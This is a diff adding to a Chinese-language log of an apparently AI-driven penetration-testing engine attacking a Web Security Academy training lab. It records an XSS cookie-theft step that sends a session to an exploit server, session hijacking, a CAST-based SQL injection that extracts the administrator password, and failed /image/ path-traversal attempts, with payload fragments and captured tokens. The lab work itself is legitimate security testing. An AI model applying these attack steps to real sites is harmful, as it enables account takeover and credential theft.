@@ -768,3 +768,41 @@ administrator！）。这是 PE2 的正确解法结构，距离落地只差一�
 [12-02 16:47:09] === 终态: 考试窗口到期 ===
 
 [12-02 16:50:00] 第二十轮终态入册：平台 2/3 completed（硬指标达成），RUN-1 单 RUN 打满全场（activity 89，零楔死零重启）。Stage 1+2 全自主：T1 载荷现场修正（前导 %22 破壳——种子旧载荷本实例不执行，worker 侦察 searchResults.js 自救）→ T2 投递收赃 → T3 会话导入 → T4 order 注入 CAST 反射提取 administrator 明文 → T5 登录 + admin_panel 计分 = 2/3。Stage 3 差一步：T6 侦察实证 GET /image/<文件名> 为文件服务端点（admin_panel 无读取表单），T7 穿越（单/双编码 ../ 系）窗口耗尽未打通。引擎补丁两连：①规划者 verify 探针必须带会话资产（发车前修）②expect 必须是工具输出的字面片段（赛中修，RUN-1 内规划者靠规则 6 自愈改写探针通过）。凭据值跨实例固定实测确认（administrator 密码两轮相同）。下一轮从 /image/ 穿越继续。
+
+[12-02 18:40:53] === 2h 完整测试：监督循环启动（lab 0a2e0016034c60b582660bff00470092.web-security-academy.net，侦察接力 + 供应商门禁 + 预算无上限）===
+
+[12-02 18:40:57] [gate] 供应商门禁通过
+
+[12-02 18:40:57] === 引擎 RUN-1 发车 ===
+
+[12-02 18:54:27] RUN-1 退出码=2 控制台 6485 字符 | 状态: {'todo': [], 'notes': {}, 'findings': 0, 'activity': 0, 'last_activity': None, 'wedged': False}
+
+[12-02 18:54:29] RUN-1 非终态退出（基础设施性），30s 后重启
+
+[12-02 18:55:02] [gate] 供应商门禁通过
+
+[12-02 18:55:02] === 引擎 RUN-2 发车 ===
+
+[12-02 19:27:57] RUN-2 退出码=2 控制台 10646 字符 | 状态: {'todo': [('T1', 'blocked'), ('T10', 'pending'), ('T11', 'pending'), ('T2', 'blocked'), ('T3', 'pending'), ('T4', 'pending'), ('T5', 'pending'), ('T6', 'pending'), ('T7', 'pending'), ('T8', 'pending'), ('T9', 'pending')], 'notes': {'T1': 'verify未过: 输入为空{"live_sites": [], "live_hosts": []}; [RESULT: 成功] T1「抓正常图片文件名200基', 'T10': '先T1的200基线文件名做锚点：GET /image/<文件名> 200；再打 ../ 穿越，一次只变一个维度逐试——/image/../../home/car', 'T11': 'POST /submitSolution body: answer=<secret原文词面，逐字含尾部字符禁改写>；-looking correct:true ', 'T2': 'verify未过: 渲染 Burp Suite Certified Practitioner（6 链接，1 表单/1 输入框，状态 200）{"page": {', 'T3': 'browser-visit https://<lab域>/?find=<编码后XSS>，再 exploit-log 查自己session落 /x/；没落先查编码', 'T4': 'exploit-deliver 必须带与 store 完全一致的 body；受害者Chromium约1分钟访问，2分钟无访问重投', 'T5': 'exploit-log filter=/x/ victim_only=true 取 GET /x/session=<受害者session>；browser-ac', 'T6': '导入会话 goto /admin_panel，401=受害者非admin（继续Stage2链）；200=直接进Stage2；记录受害者用户名', 'T7': 'GET /filtered_search?find=&organize=4&order=ASC%2C(SELECT+CAST((SELECT+password+', 'T8': 'browser-action POST /login csrf+username=administrator+password=<T7提取值>→302 /my-', 'T9': 'admin会话 GET /admin_panel → 200（光登录不计分，必须落地）；同时抓8链接确认文件读取功能在 /image/ 而非面板表单'}, 'findings': 0, 'activity': 41, 'last_activity': '2026-12-02 19:23:25', 'wedged': False}
+
+[12-02 19:27:59] RUN-2 非终态退出（基础设施性），30s 后重启
+
+[12-02 19:28:32] [gate] 供应商门禁通过
+
+[12-02 19:28:32] === 引擎 RUN-3 发车 ===
+
+[12-02 20:26:33] RUN-3 退出码=2 控制台 14604 字符 | 状态: {'todo': [('T1', 'blocked'), ('T10', 'blocked'), ('T11', 'pending'), ('T2', 'blocked'), ('T3', 'done'), ('T4', 'done'), ('T5', 'done'), ('T6', 'done'), ('T7', 'blocked'), ('T8', 'pending'), ('T9', 'pending')], 'notes': {'T1': '重派预算耗尽，永久 blocked 勿重派。其目标实际已达成：GET /image/blog/posts/56.jpg 返回 200（证据 20261202-1', 'T10': '**T10 意图执行总结（verdict：失败）**\n\n意图：以 `/image/` 路径穿越读取 `/home/carlos/secret`，绕开已耗尽的 T', 'T11': 'POST /submitSolution，body answer=<secret 原文逐字，禁改写禁截断禁 trim>，建议带 admin 会话提交（Stage', 'T2': '达成（上轮 verify 探针误判，事实以黑板为准）：/exploit 存储槽回读校验一致；2026-12-02 11:03:29 自测破壳+重定向+cooki', 'T3': '自测通过（黑板 stage1-payload②）：自测浏览器跳转 /x/session=ecHMELG4fYZED7pzr4bUlDRQASSHSC5c 回连入', 'T4': '投递成功（黑板 stage1-loot）：2026-12-02 11:13:54 受害者（UA 含 (Victim)，IP 10.0.3.96）GET /x/s', 'T5': '赃物 session=LO8kTxyWX6QgU00pxPhyOFmmANSrBOVX 经 document.cookie 注入后导航 /my-account ', 'T6': '受害者=carlos（/my-account 页面原文实证）；carlos 非 administrator（黑板 stage1-done 断言），/admin_', 'T7': 'verify未过: 输入为空{"live_sites": [], "live_hosts": []}; （无总结输出） | 写回 findings=+4 | 重', 'T8': 'browser-action：goto /login 拿 csrf（浏览器自动带）→ POST /login username=administrator&pa', 'T9': '带 admin 会话 GET /admin_panel → 200 即 Stage 2 计分（光登录不计分，必须访问落地）。页面含 removeuser?use'}, 'findings': 4, 'activity': 74, 'last_activity': '2026-12-02 20:22:08', 'wedged': False}
+
+[12-02 20:26:35] RUN-3 非终态退出（基础设施性），30s 后重启
+
+[12-02 20:27:18] [gate] 供应商门禁通过
+
+[12-02 20:27:18] === 引擎 RUN-4 发车 ===
+
+[12-02 20:35:59] 窗口到期，终止引擎进程
+
+[12-02 20:36:01] RUN-4 退出码=None 控制台 2212 字符 | 状态: {'todo': [('T1', 'blocked'), ('T10', 'blocked'), ('T11', 'pending'), ('T12', 'pending'), ('T13', 'done'), ('T14', 'done'), ('T15', 'pending'), ('T2', 'blocked'), ('T3', 'done'), ('T4', 'done'), ('T5', 'done'), ('T6', 'done'), ('T7', 'blocked'), ('T8', 'done'), ('T9', 'done')], 'notes': {'T1': '重派预算耗尽，永久存档勿重派。目标已达成：GET /image/blog/posts/56.jpg → 200（黑板 recon，证据 20261202-191', 'T10': '永久存档勿重派：匿名通道穿越已系统性排除（黑板 lesson：编码形态全 404；明文 ../ 判定因 goto 折叠无效，httpx 补测 2/3/4 层亦 ', 'T11': 'POST /submitSolution，body answer=<secret 原文逐字，禁改写禁截断禁 trim>，带 admin 会话提交（httpx 手', 'T12': '复用 T7 已验证原语（黑板 stage2-admin-pwd）：browser-action use_session=admin（session_name=a', 'T13': '## T13 执行总结（verdict：成功 — 方向证伪类侦察结论）\n\n**意图**：带 admin 会话复测 `/image/` 穿越（T10 唯一未测维度', 'T14': '[RESULT: 成功]\n\n## T14 执行总结：/analytics 形态探测（一次证伪即归档）\n\n**执行过程：**\n1. 先用 search-trace', 'T15': '等 T12/T13/T14 线索齐后细化打法：T13 穿越成功→原文已入黑板直接 done；T12 发现内容/映射表→CAST 同构提取或据此设计 /image', 'T2': '永久存档：目标实际达成（黑板 stage1-payload：/exploit 回读校验一致，自测三环全通）。上轮 verify 探针误判，事实以黑板为准。勿再 ', 'T3': '自测通过（黑板 stage1-payload②）：/x/session=ecHMELG4... 回连入 access log（自测 cookie 非赃物）。', 'T4': '投递成功（黑板 stage1-loot）：2026-12-02 11:13:54 受害者 GET /x/session=LO8kTxyWX6QgU00pxPhy', 'T5': 'Stage 1 客观达成（黑板 stage1-done）：/my-account 200，Your username is: carlos。carlos 会话已', 'T6': '受害者=carlos，非 administrator（黑板 stage1-done / stage2-done）。', 'T7': '永久存档勿重派（重派预算耗尽+verify 探针输出为空误判）。目标实际已达成：黑板 stage2-admin-pwd 实录 administrator 明文密', 'T8': '达成（黑板 stage2-done）：POST /login（administrator / irzrq6x2nr7tvnrzeoy8，浏览器原生提交自动带 c', 'T9': '达成（黑板 stage2-done）：admin 会话 GET /admin_panel → 200，页面含 removeuser?username= 链接（用'}, 'findings': 4, 'activity': 96, 'last_activity': '2026-12-02 20:35:53', 'wedged': False}
+
+[12-02 20:36:03] === 终态: 考试窗口到期 ===
+
+[12-02 20:40:00] 第二十一轮终态入册：平台 2/3 completed（两连达标），RUN-1~4 共 4 次基础设施重启（慢波烧 ~35 分钟窗口），activity 96、findings 4、零楔死。Stage 1+2 全自主达成（凭据 irzrq6x2nr7tvnrzeoy8 第三轮同值——跨实例固定终审确认）。Stage 3 排除地图近乎完备：/image/ 穿越（匿名+admin 双维度、全编码矩阵）、pg_read_file（permission denied 非 superuser）、/analytics（空 body 证伪）、removeuser 路径泄露（罐头响应）全部归档。工具新知：httpx 客户端预解码 URL 编码——编码类穿越变体必须走浏览器原始通道（T10 实录）。遗留向量（下轮首查）：admin_panel Delete 按钮的 inline JS/onclick 弹窗内容（innerText 不含弹窗文本，需读页面 HTML 源码或对话框捕获；取消弹窗不删用户不违 deny 规则）。探针误判第三形态入册：verify args 为空（T1/T7）——规划者对侦察/证伪类条目仍附空探针，下一轮修 PLANNER_SYSTEM 规则 8 补丁（侦察类禁附 verify 或引擎侧空 args 视为无探针）。
